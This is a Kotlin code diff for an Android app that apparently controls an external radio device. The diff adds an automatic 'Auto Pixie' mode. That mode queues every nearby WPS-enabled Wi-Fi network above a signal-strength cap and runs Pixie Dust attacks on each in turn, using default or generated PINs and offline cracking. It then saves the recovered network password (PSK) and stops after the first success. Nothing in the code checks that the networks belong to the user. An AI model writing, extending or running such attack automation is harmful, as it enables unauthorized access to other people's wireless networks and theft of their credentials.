@@ -10,6 +10,11 @@ import com.swp81x.nrsuite.core.wps.WpsPinAttemptResult
 import com.swp81x.nrsuite.core.wps.WpsPinGenerator
 import com.swp81x.nrsuite.core.wps.WpsPinRecord
 import com.swp81x.nrsuite.core.wps.WpsPinSource
+import com.swp81x.nrsuite.core.wps.WpsPixieAutoTarget
+import com.swp81x.nrsuite.core.wps.WpsPixieAutoTargetStatus
+import com.swp81x.nrsuite.core.wps.WPS_PIXIE_RSSI_CAP_DBM
+import com.swp81x.nrsuite.core.wps.buildWpsPixieAutoQueue
+import com.swp81x.nrsuite.core.wps.isWpsPixieRssiEligible
 import com.swp81x.nrsuite.core.wps.shouldKeepWpsScanResults
 import com.swp81x.nrsuite.core.wps.shouldRetryWpsTargetScan
 import com.swp81x.nrsuite.core.wps.WpsPixieCapturedMaterial
@@ -52,6 +57,9 @@ data class WpsPixieLiveUiState(
     val autoRetryUsed: Boolean = false,
     val lastAttemptCaptureOnly: Boolean = false,
     val retryCountdownSeconds: Int? = null,
+    val autoPixieEnabled: Boolean = false,
+    val autoPixieRunning: Boolean = false,
+    val autoPixieTargets: List<WpsPixieAutoTarget> = emptyList(),
     val progressLog: List<WpsPixieLiveLogEntry> = emptyList(),
 )
 
@@ -70,8 +78,113 @@ internal fun MainViewModel.logWpsPixieLive(message: String) {
 }
 
 internal fun MainViewModel.setWpsOnlyFilterImpl(enabled: Boolean) {
-    if (_wpsPixieLive.value.running) return
+    if (_wpsPixieLive.value.running || _wpsPixieLive.value.autoPixieRunning) return
     _wpsPixieLive.update { it.copy(wpsOnly = enabled) }
+}
+
+internal fun MainViewModel.setAutoPixieEnabledImpl(enabled: Boolean) {
+    val current = _wpsPixieLive.value
+    if (current.running || current.autoPixieRunning) return
+    if (current.autoPixieEnabled == enabled) return
+    val queue = if (enabled) buildWpsPixieAutoQueue(current.targets) else emptyList()
+    val eligibleCount = queue.count { it.status == WpsPixieAutoTargetStatus.QUEUED }
+    _wpsPixieLive.update {
+        it.copy(
+            autoPixieEnabled = enabled,
+            autoPixieTargets = queue,
+            selectedTarget = if (enabled) null else it.selectedTarget,
+            material = null,
+            firstHalfValid = null,
+            recoveredPin = null,
+            psk = null,
+            error = null,
+            locked = false,
+            stage = "",
+            message = when {
+                !enabled -> ""
+                queue.isEmpty() -> "No actionable WPS targets in the current scan snapshot."
+                eligibleCount == 0 -> "All discovered WPS targets are weaker than $WPS_PIXIE_RSSI_CAP_DBM dBm."
+                else -> "$eligibleCount target(s) queued from the current scan snapshot."
+            },
+            autoRetryUsed = false,
+            lastAttemptCaptureOnly = false,
+            retryCountdownSeconds = null,
+        )
+    }
+    if (enabled) {
+        logWpsPixieLive(
+            "Auto Pixie enabled: $eligibleCount target(s) at or stronger than " +
+                "$WPS_PIXIE_RSSI_CAP_DBM dBm; ${queue.count { it.status == WpsPixieAutoTargetStatus.SKIPPED }} skipped.",
+        )
+    } else {
+        logWpsPixieLive("Auto Pixie disabled.")
+    }
+}
+
+internal fun MainViewModel.startAutoPixieImpl() {
+    val activeSession = session
+    val current = _wpsPixieLive.value
+    if (activeSession == null) {
+        _wpsPixieLive.update { it.copy(error = "Connect to a device first.") }
+        return
+    }
+    if (current.running || current.autoPixieRunning || current.scanning) return
+    val queue = buildWpsPixieAutoQueue(current.targets)
+    val eligibleCount = queue.count { it.status == WpsPixieAutoTargetStatus.QUEUED }
+    if (eligibleCount == 0) {
+        val message = if (queue.isEmpty()) {
+            "No actionable WPS targets in the current scan snapshot."
+        } else {
+            "All discovered WPS targets are weaker than $WPS_PIXIE_RSSI_CAP_DBM dBm."
+        }
+        _wpsPixieLive.update {
+            it.copy(
+                autoPixieEnabled = true,
+                autoPixieTargets = queue,
+                error = message,
+                message = message,
+                stage = "auto-empty",
+            )
+        }
+        logWpsPixieLive("Auto Pixie not started: $message")
+        return
+    }
+    wpsPixieAutoAdvanceJob?.cancel()
+    wpsPixieAutoAdvanceJob = null
+    _wpsPixieLive.update {
+        it.copy(
+            autoPixieEnabled = true,
+            autoPixieRunning = true,
+            autoPixieTargets = queue,
+            running = false,
+            runId = null,
+            selectedTarget = null,
+            candidatePin = "",
+            candidateSource = null,
+            material = null,
+            firstHalfValid = null,
+            recoveredPin = null,
+            psk = null,
+            error = null,
+            locked = false,
+            stage = "auto-queued",
+            message = "Auto Pixie started with $eligibleCount eligible target(s).",
+            autoRetryUsed = false,
+            lastAttemptCaptureOnly = false,
+            retryCountdownSeconds = null,
+            progressLog = emptyList(),
+        )
+    }
+    logWpsPixieLive(
+        "Auto Pixie started using the current scan snapshot: $eligibleCount eligible, " +
+            "${queue.count { it.status == WpsPixieAutoTargetStatus.SKIPPED }} skipped below " +
+            "$WPS_PIXIE_RSSI_CAP_DBM dBm.",
+    )
+    appendLog(
+        "WPS Pixie: Auto Pixie started with $eligibleCount target(s); " +
+            "strongest RSSI first, one at a time.",
+    )
+    startNextAutoPixieTarget()
 }
 
 internal fun MainViewModel.scanWpsTargetsImpl() {
@@ -80,7 +193,11 @@ internal fun MainViewModel.scanWpsTargetsImpl() {
         appendLog("WPS Pixie: connect to a device before scanning.", level = LogLevel.ERROR)
         return
     }
-    if (_wpsPixieLive.value.scanning || _wpsPixieLive.value.running) return
+    if (_wpsPixieLive.value.scanning || _wpsPixieLive.value.running ||
+        _wpsPixieLive.value.autoPixieRunning
+    ) {
+        return
+    }
     wpsTargetScanJob?.cancel()
     wifiScanDestination = WifiScanDestination.WPS
     _wpsPixieLive.update {
@@ -88,6 +205,7 @@ internal fun MainViewModel.scanWpsTargetsImpl() {
             scanning = true,
             targets = emptyList(),
             selectedTarget = null,
+            autoPixieTargets = if (it.autoPixieEnabled) emptyList() else it.autoPixieTargets,
             material = null,
             firstHalfValid = null,
             recoveredPin = null,
@@ -149,7 +267,16 @@ internal fun MainViewModel.scanWpsTargetsImpl() {
             if (wifiScanDestination == WifiScanDestination.WPS) {
                 wifiScanDestination = null
             }
-            _wpsPixieLive.update { it.copy(scanning = false) }
+            _wpsPixieLive.update { state ->
+                state.copy(
+                    scanning = false,
+                    autoPixieTargets = if (state.autoPixieEnabled) {
+                        buildWpsPixieAutoQueue(state.targets)
+                    } else {
+                        state.autoPixieTargets
+                    },
+                )
+            }
             wpsTargetScanJob = null
         }
     }
@@ -202,22 +329,16 @@ internal fun MainViewModel.observeWpsLockScanTargetImpl(ap: com.swp81x.nrsuite.c
 }
 
 internal fun MainViewModel.selectWpsTargetImpl(target: NetworkTarget) {
-    if (_wpsPixieLive.value.running) return
+    if (_wpsPixieLive.value.running || _wpsPixieLive.value.autoPixieRunning) return
     if (!target.wps) {
         logWpsPixieLive("Ignoring non-WPS target ${target.bssid}.")
         return
     }
-    val stored = _wpsPins.value.firstOrNull {
-        it.bssid.equals(target.bssid, ignoreCase = true) && it.lastResult != WpsPinAttemptResult.LOCKED
-    }
-    val generated = WpsPinGenerator.getLikely(target.bssid)
-    val candidatePin = stored?.pin ?: generated ?: "12345670"
-    val source = when {
-        stored != null && stored.verified -> WpsPinSource.STORED
-        stored != null -> stored.source
-        generated != null -> WpsPinSource.GENERATED
-        else -> WpsPinSource.GENERATED
-    }
+    val resolved = resolveWpsPixieCandidate(target)
+    val stored = resolved.stored
+    val generated = resolved.generated
+    val candidatePin = resolved.pin
+    val source = resolved.source
     _wpsPixieLive.update {
         it.copy(
             selectedTarget = target,
@@ -243,7 +364,7 @@ internal fun MainViewModel.selectWpsTargetImpl(target: NetworkTarget) {
 }
 
 internal fun MainViewModel.setWpsCandidatePinImpl(value: String) {
-    if (_wpsPixieLive.value.running) return
+    if (_wpsPixieLive.value.running || _wpsPixieLive.value.autoPixieRunning) return
     val normalized = value.filter { it.isDigit() }.take(8)
     _wpsPixieLive.update { state ->
         state.copy(
@@ -269,7 +390,7 @@ internal fun MainViewModel.setWpsCandidatePinImpl(value: String) {
 }
 
 internal fun MainViewModel.useGeneratedWpsPinImpl() {
-    if (_wpsPixieLive.value.running) return
+    if (_wpsPixieLive.value.running || _wpsPixieLive.value.autoPixieRunning) return
     val target = _wpsPixieLive.value.selectedTarget ?: return
     val generated = WpsPinGenerator.getLikely(target.bssid)
     val pin = generated ?: "12345670"
@@ -305,14 +426,29 @@ internal fun MainViewModel.startWpsPixieLiveAttemptImpl(
     val state = _wpsPixieLive.value
     val target = state.selectedTarget
     if (activeSession == null) {
-        _wpsPixieLive.update { it.copy(error = "Connect to a device first.") }
+        val message = "Connect to a device first."
+        _wpsPixieLive.update { it.copy(running = false, error = message, stage = "error") }
+        failCurrentAutoPixieTarget(message)
         return
     }
     if (target == null) {
-        _wpsPixieLive.update { it.copy(error = "Select a WPS target first.") }
+        val message = "Select a WPS target first."
+        _wpsPixieLive.update { it.copy(running = false, error = message, stage = "error") }
+        failCurrentAutoPixieTarget(message)
         return
     }
     if (state.running) return
+    if (!isWpsPixieRssiEligible(target.rssi)) {
+        val message = "Target RSSI ${target.rssi} dBm is weaker than the " +
+            "$WPS_PIXIE_RSSI_CAP_DBM dBm hard cap."
+        _wpsPixieLive.update {
+            it.copy(running = false, error = message, stage = "rssi-blocked")
+        }
+        logWpsPixieLive("Blocked WPS attempt: $message")
+        appendLog("WPS Pixie: $message", level = LogLevel.ERROR)
+        failCurrentAutoPixieTarget(message)
+        return
+    }
     val pin = pinOverride ?: state.candidatePin
     val source = sourceOverride ?: state.candidateSource ?: WpsPinSource.MANUAL
     val automaticRetry = pinOverride != null
@@ -321,7 +457,9 @@ internal fun MainViewModel.startWpsPixieLiveAttemptImpl(
     // validation. Stored/manual/recovered PINs still use the full M4-M8 path.
     val captureOnly = !automaticRetry && source == WpsPinSource.GENERATED
     if (pin.length != 8 && pin.length != 4) {
-        _wpsPixieLive.update { it.copy(error = "PIN must be 4 or 8 digits.") }
+        val message = "PIN must be 4 or 8 digits."
+        _wpsPixieLive.update { it.copy(running = false, error = message, stage = "error") }
+        failCurrentAutoPixieTarget(message)
         return
     }
     val runId = UUID.randomUUID().toString()
@@ -388,25 +526,53 @@ internal fun MainViewModel.startWpsPixieLiveAttemptImpl(
             } + if (memoryDetail.isBlank()) "" else " [$memoryDetail]"
             _wpsPixieLive.update { it.copy(running = false, error = message, stage = "error") }
             appendLog("WPS Pixie attempt failed to start: $message", level = LogLevel.ERROR)
+            failCurrentAutoPixieTarget(message)
         }
     }
 }
 
 internal fun MainViewModel.stopWpsPixieLiveAttemptImpl() {
     val activeSession = session
-    val runId = _wpsPixieLive.value.runId
+    val current = _wpsPixieLive.value
+    val runId = current.runId
+    val stoppingAutoQueue = current.autoPixieRunning
     wpsPixiePrepareWatchdogJob?.cancel()
     wpsPixiePrepareWatchdogJob = null
     wpsPixieM1WatchdogJob?.cancel()
     wpsPixieM1WatchdogJob = null
+    wpsPixieAutoAdvanceJob?.cancel()
+    wpsPixieAutoAdvanceJob = null
     wpsPixieLiveJob?.cancel()
     wpsPixieLiveJob = null
-    _wpsPixieLive.update {
-        it.copy(
+    _wpsPixieLive.update { state ->
+        val autoTargets = if (stoppingAutoQueue) {
+            state.autoPixieTargets.map { target ->
+                when (target.status) {
+                    WpsPixieAutoTargetStatus.RUNNING,
+                    WpsPixieAutoTargetStatus.PIN_RECOVERED,
+                    WpsPixieAutoTargetStatus.QUEUED -> target.copy(
+                        status = WpsPixieAutoTargetStatus.SKIPPED,
+                        message = "Stopped by user",
+                    )
+
+                    else -> target
+                }
+            }
+        } else {
+            state.autoPixieTargets
+        }
+        state.copy(
             running = false,
-            stage = "stopped",
-            message = "Stopping WPS attempt...",
+            autoPixieRunning = false,
+            autoPixieTargets = autoTargets,
+            stage = if (stoppingAutoQueue) "auto-complete" else "stopped",
+            message = if (stoppingAutoQueue) {
+                "Auto Pixie stopped by user."
+            } else {
+                "Stopping WPS attempt..."
+            },
             retryCountdownSeconds = null,
+            error = null,
         )
     }
     if (activeSession != null) {
@@ -462,6 +628,9 @@ internal fun MainViewModel.handleWpsPixieLiveEventImpl(event: JSONObject) {
             logWpsPixieLive(
                 if (message.isBlank()) stage else "$stage: $message",
             )
+            updateCurrentAutoPixieTarget(
+                message = if (message.isBlank()) stage else "$stage: $message",
+            )
         }
 
         "wps_pixie_wrong_pin" -> {
@@ -489,6 +658,7 @@ internal fun MainViewModel.handleWpsPixieLiveEventImpl(event: JSONObject) {
                     lastAttemptCaptureOnly = m3Only,
                 )
             }
+            updateCurrentAutoPixieTarget(message = message)
             logWpsPixieLive(
                 (if (m3Only) "M3 material captured." else "PIN rejected.") +
                     if (event.has("first_half_valid")) {
@@ -498,12 +668,14 @@ internal fun MainViewModel.handleWpsPixieLiveEventImpl(event: JSONObject) {
                     },
             )
             if (material == null) {
+                val failure = "Firmware did not provide complete M1/M2/M3 material."
                 _wpsPixieLive.update {
                     it.copy(
                         running = false,
-                        error = "Firmware did not provide complete M1/M2/M3 material.",
+                        error = failure,
                     )
                 }
+                failCurrentAutoPixieTarget(failure)
                 return
             }
             startAutomaticWpsPixieCrack(material)
@@ -531,6 +703,7 @@ internal fun MainViewModel.handleWpsPixieLiveEventImpl(event: JSONObject) {
             if (target != null && psk.isNotBlank()) {
                 logWpsPixieLive("PSK recovered and saved for ${target.ssid}.")
                 saveWpsPixieSuccessImpl(target, pin, psk)
+                completeAutoPixieWithPsk(pin, psk)
             }
         }
 
@@ -546,7 +719,7 @@ internal fun MainViewModel.handleWpsPixieLiveEventImpl(event: JSONObject) {
                 if (locked) "AP may be WPS locked. Wait before retrying." else "WPS attempt failed."
             }
             val current = _wpsPixieLive.value
-            if (stopped && (!current.running || current.stage == "stopped" || current.error != null)) {
+            if (stopped && !current.running && !current.autoPixieRunning) {
                 return
             }
             _wpsPixieLive.update {
@@ -596,8 +769,10 @@ internal fun MainViewModel.handleWpsPixieLiveEventImpl(event: JSONObject) {
                     "WPS Pixie: $message" + if (rxDiagnostics.isBlank()) "" else " [$rxDiagnostics]",
                     level = LogLevel.ERROR,
                 )
+                failCurrentAutoPixieTarget(message)
             } else {
                 logWpsPixieLive(message)
+                failCurrentAutoPixieTarget(message)
             }
         }
     }
@@ -607,12 +782,14 @@ private fun MainViewModel.startAutomaticWpsPixieCrack(material: WpsPixieCaptured
     val target = _wpsPixieLive.value.selectedTarget ?: return
     val state = _wpsPixieLive.value
     if (state.autoRetryUsed) {
+        val message = "Recovered PIN also failed. Stop and check for WPS lockout."
         _wpsPixieLive.update {
             it.copy(
                 running = false,
-                error = "Recovered PIN also failed. Stop and check for WPS lockout.",
+                error = message,
             )
         }
+        failCurrentAutoPixieTarget(message)
         return
     }
     wpsPixiePrepareWatchdogJob?.cancel()
@@ -650,13 +827,13 @@ private fun MainViewModel.startAutomaticWpsPixieCrack(material: WpsPixieCaptured
                         (fallbackPin.length == 4 || fallbackPin.length == 8)
 
                 if (!canTryCandidateOnline) {
+                    val message =
+                        "Offline Pixie Dust crack found no PIN. AP may be locked or material is invalid."
                     appendLog("WPS Pixie: offline PIN search found no match.", level = LogLevel.ERROR)
                     _wpsPixieLive.update {
-                        it.copy(
-                            running = false,
-                            error = "Offline Pixie Dust crack found no PIN. AP may be locked or material is invalid.",
-                        )
+                        it.copy(running = false, error = message)
                     }
+                    failCurrentAutoPixieTarget(message)
                     return@launch
                 }
 
@@ -681,9 +858,11 @@ private fun MainViewModel.startAutomaticWpsPixieCrack(material: WpsPixieCaptured
                 val activeSession = session
                 val runId = _wpsPixieLive.value.runId
                 if (activeSession == null || runId.isNullOrBlank()) {
+                    val message = "WPS session is no longer available."
                     _wpsPixieLive.update {
-                        it.copy(running = false, error = "WPS session is no longer available.")
+                        it.copy(running = false, error = message)
                     }
+                    failCurrentAutoPixieTarget(message)
                     return@launch
                 }
                 val response = runCatching {
@@ -711,6 +890,7 @@ private fun MainViewModel.startAutomaticWpsPixieCrack(material: WpsPixieCaptured
                         it.copy(running = false, stage = "error", error = message)
                     }
                     appendLog("WPS Pixie: $message", level = LogLevel.ERROR)
+                    failCurrentAutoPixieTarget(message)
                     return@launch
                 }
                 logWpsPixieLive(
@@ -742,12 +922,15 @@ private fun MainViewModel.startAutomaticWpsPixieCrack(material: WpsPixieCaptured
                     message = "Sending recovered PIN into the active WPS session...",
                 )
             }
+            markAutoPixiePinRecovered(recovered.pin)
             val activeSession = session
             val runId = _wpsPixieLive.value.runId
             if (activeSession == null || runId.isNullOrBlank()) {
+                val message = "WPS session is no longer available."
                 _wpsPixieLive.update {
-                    it.copy(running = false, error = "WPS session is no longer available.")
+                    it.copy(running = false, error = message)
                 }
+                failCurrentAutoPixieTarget(message)
                 return@launch
             }
             val response = runCatching {
@@ -770,18 +953,18 @@ private fun MainViewModel.startAutomaticWpsPixieCrack(material: WpsPixieCaptured
                     it.copy(running = false, stage = "error", error = message)
                 }
                 appendLog("WPS Pixie: $message", level = LogLevel.ERROR)
+                failCurrentAutoPixieTarget(message)
                 return@launch
             }
             logWpsPixieLive("Recovered PIN accepted by firmware; waiting for M5-M8.")
         } catch (cancelled: CancellationException) {
             throw cancelled
         } catch (error: Throwable) {
+            val message = error.message ?: error.javaClass.simpleName
             _wpsPixieLive.update {
-                it.copy(
-                    running = false,
-                    error = error.message ?: error.javaClass.simpleName,
-                )
+                it.copy(running = false, error = message)
             }
+            failCurrentAutoPixieTarget(message)
         }
     }
 }
@@ -821,6 +1004,7 @@ private fun MainViewModel.armWpsPixiePrepareWatchdog(runId: String?) {
         }
         logWpsPixieLive("ERROR: $message")
         appendLog("WPS Pixie: $message", level = LogLevel.ERROR)
+        failCurrentAutoPixieTarget(message)
         val activeSession = session
         if (activeSession != null) {
             runCatching {
@@ -860,6 +1044,7 @@ private fun MainViewModel.armWpsPixieM1Watchdog(runId: String?) {
         }
         logWpsPixieLive("ERROR: $message")
         appendLog("WPS Pixie: $message", level = LogLevel.ERROR)
+        failCurrentAutoPixieTarget(message)
         val activeSession = session
         if (activeSession != null) {
             runCatching {
@@ -937,6 +1122,267 @@ private fun MainViewModel.saveWpsPixieSuccessImpl(target: NetworkTarget, pin: St
 }
 
 
+private data class ResolvedWpsPixieCandidate(
+    val pin: String,
+    val source: WpsPinSource,
+    val stored: WpsPinRecord?,
+    val generated: String?,
+)
+
+private fun MainViewModel.resolveWpsPixieCandidate(
+    target: NetworkTarget,
+): ResolvedWpsPixieCandidate {
+    val stored = _wpsPins.value.firstOrNull {
+        it.bssid.equals(target.bssid, ignoreCase = true) &&
+            it.lastResult != WpsPinAttemptResult.LOCKED
+    }
+    val generated = WpsPinGenerator.getLikely(target.bssid)
+    val pin = stored?.pin ?: generated ?: "12345670"
+    val source = when {
+        stored != null && stored.verified -> WpsPinSource.STORED
+        stored != null -> stored.source
+        generated != null -> WpsPinSource.GENERATED
+        else -> WpsPinSource.GENERATED
+    }
+    return ResolvedWpsPixieCandidate(pin, source, stored, generated)
+}
+
+private fun MainViewModel.updateCurrentAutoPixieTarget(
+    status: WpsPixieAutoTargetStatus? = null,
+    message: String? = null,
+    pin: String? = null,
+    psk: String? = null,
+) {
+    _wpsPixieLive.update { state ->
+        if (!state.autoPixieRunning) return@update state
+        val index = state.autoPixieTargets.indexOfFirst {
+            it.status == WpsPixieAutoTargetStatus.RUNNING ||
+                it.status == WpsPixieAutoTargetStatus.PIN_RECOVERED
+        }
+        if (index < 0) return@update state
+        val updated = state.autoPixieTargets.toMutableList()
+        val existing = updated[index]
+        updated[index] = existing.copy(
+            status = status ?: existing.status,
+            message = message ?: existing.message,
+            pin = pin ?: existing.pin,
+            psk = psk ?: existing.psk,
+        )
+        state.copy(autoPixieTargets = updated)
+    }
+}
+
+private fun MainViewModel.startNextAutoPixieTarget() {
+    val state = _wpsPixieLive.value
+    if (!state.autoPixieRunning) return
+    val queueIndex = state.autoPixieTargets.indexOfFirst {
+        it.status == WpsPixieAutoTargetStatus.QUEUED
+    }
+    if (queueIndex < 0) {
+        finishAutoPixieQueue()
+        return
+    }
+    val queued = state.autoPixieTargets[queueIndex]
+    val target = queued.target
+    if (!isWpsPixieRssiEligible(target.rssi)) {
+        _wpsPixieLive.update { current ->
+            val index = current.autoPixieTargets.indexOfFirst {
+                it.target.bssid.equals(target.bssid, ignoreCase = true) &&
+                    it.status == WpsPixieAutoTargetStatus.QUEUED
+            }
+            if (index < 0 || !current.autoPixieRunning) {
+                current
+            } else {
+                val updated = current.autoPixieTargets.toMutableList()
+                updated[index] = updated[index].copy(
+                    status = WpsPixieAutoTargetStatus.SKIPPED,
+                    message = "Skipped · RSSI below $WPS_PIXIE_RSSI_CAP_DBM dBm",
+                )
+                current.copy(autoPixieTargets = updated)
+            }
+        }
+        startNextAutoPixieTarget()
+        return
+    }
+    val candidate = resolveWpsPixieCandidate(target)
+    val latest = _wpsPixieLive.value
+    if (!latest.autoPixieRunning) return
+    val currentIndex = latest.autoPixieTargets.indexOfFirst {
+        it.target.bssid.equals(target.bssid, ignoreCase = true) &&
+            it.status == WpsPixieAutoTargetStatus.QUEUED
+    }
+    if (currentIndex < 0) return
+    _wpsPixieLive.update { current ->
+        val index = current.autoPixieTargets.indexOfFirst {
+            it.target.bssid.equals(target.bssid, ignoreCase = true) &&
+                it.status == WpsPixieAutoTargetStatus.QUEUED
+        }
+        if (index < 0 || !current.autoPixieRunning) {
+            current
+        } else {
+            val updated = current.autoPixieTargets.toMutableList()
+            updated[index] = updated[index].copy(
+                status = WpsPixieAutoTargetStatus.RUNNING,
+                message = "Running · ${candidate.source.name.lowercase()} PIN",
+            )
+            current.copy(
+                autoPixieTargets = updated,
+                selectedTarget = target,
+                candidatePin = candidate.pin,
+                candidateSource = candidate.source,
+                material = null,
+                firstHalfValid = null,
+                recoveredPin = null,
+                psk = null,
+                error = null,
+                locked = false,
+                stage = "auto-starting",
+                message = "Auto Pixie: starting ${target.ssid.ifBlank { "(hidden)" }}.",
+                autoRetryUsed = false,
+                lastAttemptCaptureOnly = candidate.source == WpsPinSource.GENERATED,
+                retryCountdownSeconds = null,
+                runId = null,
+            )
+        }
+    }
+    logWpsPixieLive(
+        "Auto Pixie: running ${target.ssid.ifBlank { "(hidden)" }} (${target.bssid}) " +
+            "at ${target.rssi} dBm with ${candidate.source.name.lowercase()} PIN.",
+    )
+    startWpsPixieLiveAttemptImpl()
+}
+
+private fun MainViewModel.markAutoPixiePinRecovered(pin: String) {
+    updateCurrentAutoPixieTarget(
+        status = WpsPixieAutoTargetStatus.PIN_RECOVERED,
+        message = "PIN recovered · continuing M4-M8",
+        pin = pin,
+    )
+}
+
+private fun MainViewModel.failCurrentAutoPixieTarget(message: String) {
+    val state = _wpsPixieLive.value
+    if (!state.autoPixieRunning) return
+    val index = state.autoPixieTargets.indexOfFirst {
+        it.status == WpsPixieAutoTargetStatus.RUNNING ||
+            it.status == WpsPixieAutoTargetStatus.PIN_RECOVERED
+    }
+    if (index < 0) return
+    val target = state.autoPixieTargets[index].target
+    var markedFailed = false
+    _wpsPixieLive.update { current ->
+        if (!current.autoPixieRunning) return@update current
+        val currentIndex = current.autoPixieTargets.indexOfFirst {
+            it.status == WpsPixieAutoTargetStatus.RUNNING ||
+                it.status == WpsPixieAutoTargetStatus.PIN_RECOVERED
+        }
+        if (currentIndex < 0) return@update current
+        markedFailed = true
+        val updated = current.autoPixieTargets.toMutableList()
+        updated[currentIndex] = updated[currentIndex].copy(
+            status = WpsPixieAutoTargetStatus.FAILED,
+            message = message,
+        )
+        current.copy(
+            autoPixieTargets = updated,
+            stage = "auto-next",
+            message = "Auto Pixie: ${target.ssid.ifBlank { "(hidden)" }} failed; continuing queue.",
+            retryCountdownSeconds = null,
+        )
+    }
+    if (!markedFailed) return
+    logWpsPixieLive(
+        "Auto Pixie: ${target.ssid.ifBlank { "(hidden)" }} failed: $message",
+    )
+    appendLog(
+        "WPS Pixie: Auto Pixie target ${target.bssid} failed: $message",
+        level = LogLevel.ERROR,
+    )
+    wpsPixieAutoAdvanceJob?.cancel()
+    wpsPixieAutoAdvanceJob = scope.launch {
+        delay(800)
+        wpsPixieAutoAdvanceJob = null
+        startNextAutoPixieTarget()
+    }
+}
+
+private fun MainViewModel.completeAutoPixieWithPsk(pin: String, psk: String) {
+    val state = _wpsPixieLive.value
+    if (!state.autoPixieRunning) return
+    wpsPixieAutoAdvanceJob?.cancel()
+    wpsPixieAutoAdvanceJob = null
+    _wpsPixieLive.update { current ->
+        if (!current.autoPixieRunning) return@update current
+        val index = current.autoPixieTargets.indexOfFirst {
+            it.status == WpsPixieAutoTargetStatus.RUNNING ||
+                it.status == WpsPixieAutoTargetStatus.PIN_RECOVERED
+        }
+        if (index < 0) return@update current
+        val updated = current.autoPixieTargets.mapIndexed { itemIndex, item ->
+            if (itemIndex == index) {
+                item.copy(
+                    status = WpsPixieAutoTargetStatus.PSK_RECOVERED,
+                    message = "PSK recovered · saved to Credential Manager",
+                    pin = pin,
+                    psk = psk,
+                )
+            } else if (item.status == WpsPixieAutoTargetStatus.QUEUED) {
+                item.copy(
+                    status = WpsPixieAutoTargetStatus.SKIPPED,
+                    message = "Not attempted · stopped after first PSK recovery",
+                )
+            } else {
+                item
+            }
+        }
+        current.copy(
+            autoPixieTargets = updated,
+            autoPixieRunning = false,
+            stage = "auto-complete",
+            message = "Auto Pixie stopped after the first successful PSK recovery.",
+            psk = psk,
+            recoveredPin = pin,
+            retryCountdownSeconds = null,
+            error = null,
+        )
+    }
+    logWpsPixieLive("Auto Pixie: first PSK recovered; remaining targets were not attempted.")
+}
+
+private fun MainViewModel.finishAutoPixieQueue() {
+    val state = _wpsPixieLive.value
+    if (!state.autoPixieRunning) return
+    if (state.autoPixieTargets.any {
+            it.status == WpsPixieAutoTargetStatus.QUEUED ||
+                it.status == WpsPixieAutoTargetStatus.RUNNING ||
+                it.status == WpsPixieAutoTargetStatus.PIN_RECOVERED
+        }
+    ) {
+        return
+    }
+    val recovered = state.autoPixieTargets.count {
+        it.status == WpsPixieAutoTargetStatus.PSK_RECOVERED
+    }
+    val failed = state.autoPixieTargets.count {
+        it.status == WpsPixieAutoTargetStatus.FAILED
+    }
+    val skipped = state.autoPixieTargets.count {
+        it.status == WpsPixieAutoTargetStatus.SKIPPED
+    }
+    val summary = "Auto Pixie finished: $recovered recovered, $failed failed, $skipped skipped."
+    _wpsPixieLive.update {
+        it.copy(
+            autoPixieRunning = false,
+            stage = "auto-complete",
+            message = summary,
+            retryCountdownSeconds = null,
+            error = null,
+        )
+    }
+    logWpsPixieLive(summary)
+    appendLog("WPS Pixie: $summary")
+}
+
 internal fun MainViewModel.clearWpsPixieLiveLogImpl() {
     _wpsPixieLive.update { it.copy(progressLog = emptyList()) }
 }
@@ -954,6 +1400,8 @@ internal fun MainViewModel.resetWpsPixieLiveScreenImpl() {
     wpsPixiePrepareWatchdogJob = null
     wpsPixieM1WatchdogJob?.cancel()
     wpsPixieM1WatchdogJob = null
+    wpsPixieAutoAdvanceJob?.cancel()
+    wpsPixieAutoAdvanceJob = null
     wpsPixieLiveJob?.cancel()
     wpsPixieLiveJob = null
     wpsPixieLiveAuthKeyCache.clear()
